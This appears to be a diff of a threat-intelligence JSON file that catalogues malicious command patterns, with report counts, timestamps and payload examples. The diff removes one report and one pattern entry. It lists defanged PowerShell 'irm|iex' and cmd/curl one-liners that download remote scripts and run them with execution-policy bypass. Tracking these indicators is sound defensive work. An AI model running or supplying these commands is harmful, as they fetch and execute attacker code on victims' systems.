@@ -1,12 +1,11 @@
 [
   {
     "Pattern": "irm <URL>|iex",
-    "DistinctPayloadCount": 212,
-    "ReportCount": 212,
-    "FirstSeen": "2026-12-09T17:42:29.523000+00:00",
+    "DistinctPayloadCount": 211,
+    "ReportCount": 211,
+    "FirstSeen": "2026-12-09T18:12:33.860000+00:00",
     "LastSeen": "2026-12-14T17:42:12.562000+00:00",
     "ReportIds": [
-      "cmxgf1hlc03ve0omlfh64hibr",
       "cmxgg462p04o10omlwlvccrup",
       "cmxgg4g6h04ov0omlvpo5uuo2",
       "cmxggkher05fj0omlpz177kas",
@@ -308,7 +307,6 @@
       "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=ba3d|iex",
       "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=beb7|iex",
       "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=c119|iex",
-      "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=c4a5|iex",
       "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=cb1f|iex",
       "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=cfe7|iex",
       "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=d0dd|iex",
@@ -1011,19 +1009,6 @@
     ],
     "PayloadExamples": [
       "cmD /c cd /d %tmp%\\u0026\\u0026curl -skL -Lo %tmp%\\\\z.ps1 \\\"https://gldenllc[.]com/ePU8Z\\\"\\u0026\\u0026powershell -ep bypass -f %tmp%\\\\z.ps1\";"
-    ]
-  },
-  {
-    "Pattern": "(irm '<URL>' -UserAgent 'WUA/<WUA_ID>' -Headers @{'X-WUA'='<WUA_ID>'})|iex",
-    "DistinctPayloadCount": 1,
-    "ReportCount": 1,
-    "FirstSeen": "2026-12-09T17:43:41.938000+00:00",
-    "LastSeen": "2026-12-09T17:43:41.938000+00:00",
-    "ReportIds": [
-      "cmxgf31hl03wm0omlafxhmhcg"
-    ],
-    "PayloadExamples": [
-      "(irm 'https://cosmical2049[.]com/startapv2/f9b9bfb54f8b30ec' -UserAgent 'WUA/b1d0126493' -Headers @{'X-WUA'='b1d0126493'})|iex"
     ]
   },
   {
